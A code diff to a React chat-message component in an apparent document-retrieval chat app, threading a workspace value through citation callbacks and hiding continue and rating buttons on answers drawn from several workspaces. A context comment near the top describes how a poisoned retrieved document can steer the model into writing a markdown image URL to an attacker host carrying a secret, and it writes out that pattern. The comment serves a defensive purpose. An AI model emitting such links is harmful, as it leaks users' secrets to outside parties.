@@ -33,6 +33,7 @@ import { quotesOf } from './chat/quotes';
 import { STREAMING_STAGE_LABELS } from '../utils/stages';
 import './ChatMessage.css';
 import { formatCost } from '../utils/cost';
+import { spansWorkspaces } from '../utils/savedCheck';
 
 // Answers quote retrieved documents, and a poisoned document can steer the model into
 // writing `![](https://attacker/?q=<secret>)` — which the browser would fetch the moment
@@ -254,7 +255,12 @@ interface ChatMessageProps {
   // FeedbackPayload above.
   onFeedback?: (payload: FeedbackPayload) => void;
   /** `highlights`: the cited passages to mark in the document (CitationResponse.spans). */
-  onOpenSource?: (filename: string, chunkId: string, highlights?: string[]) => void;
+  onOpenSource?: (
+    filename: string,
+    chunkId: string,
+    highlights?: string[],
+    workspace?: string | null,
+  ) => void;
   onCitationHover?: (citation: CitationResponse) => void;
   onCitationLeave?: () => void;
   // A question is in flight: Regenerate and Retry would be silently ignored by useChat.
@@ -429,6 +435,8 @@ function ChatMessage({
   // would just resubmit the same signal, so the buttons disable after the first pick.
   // Seeded from the turn so a remount (reload, conversation switch) can't re-enable them.
   const [feedbackGiven, setFeedbackGiven] = useState<FeedbackRating | null>(turn.feedback ?? null);
+  // An answer drawn from several workspaces ("Also search"): not continued or rated.
+  const fromSeveralWorkspaces = spansWorkspaces(turn.sources);
   // Follows the turn when a rating that failed to send is taken back.
   useEffect(() => setFeedbackGiven(turn.feedback ?? null), [turn.feedback]);
   const copyTimerRef = useRef<ReturnType<typeof setTimeout> | undefined>(undefined);
@@ -526,7 +534,7 @@ function ChatMessage({
           <InlineCitation
             number={number}
             source={source}
-            onOpen={() => onOpenSource?.(source.filename, source.chunk_id, quotesOf(source))}
+            onOpen={() => onOpenSource?.(source.filename, source.chunk_id, quotesOf(source), source.workspace)}
             onHoverStart={() => onCitationHover?.(source)}
             onHoverEnd={onCitationLeave}
           />
@@ -705,6 +713,7 @@ function ChatMessage({
               {turn.content &&
                 (turn.truncated || turn.stopped || turn.incomplete) &&
                 !turn.cannotContinue &&
+                !fromSeveralWorkspaces &&
                 !turn.continueAddedNothing &&
                 turn.traceId &&
                 regenerateQuestion &&
@@ -741,8 +750,10 @@ function ChatMessage({
                   />
                 )}
               {/* Not on a stopped answer: rating a fragment sent a misleading row. */}
+              {/* Nor on one from several workspaces: its text would be kept in one. */}
               {turn.content &&
                 feedbackEnabled &&
+                !fromSeveralWorkspaces &&
                 regenerateQuestion &&
                 onFeedback &&
                 !streamStage &&
@@ -836,7 +847,11 @@ function ChatMessage({
                 current={turn.content}
                 onUse={onUseVersion && !busy ? (index) => onUseVersion(turn.id, index) : undefined}
                 components={MARKDOWN_COMPONENTS}
-                onOpenSource={onOpenSource ? (filename, chunkId) => onOpenSource(filename, chunkId) : undefined}
+                onOpenSource={
+                  onOpenSource
+                    ? (filename, chunkId, workspace) => onOpenSource(filename, chunkId, undefined, workspace)
+                    : undefined
+                }
               />
             )}
             <AnswerSources
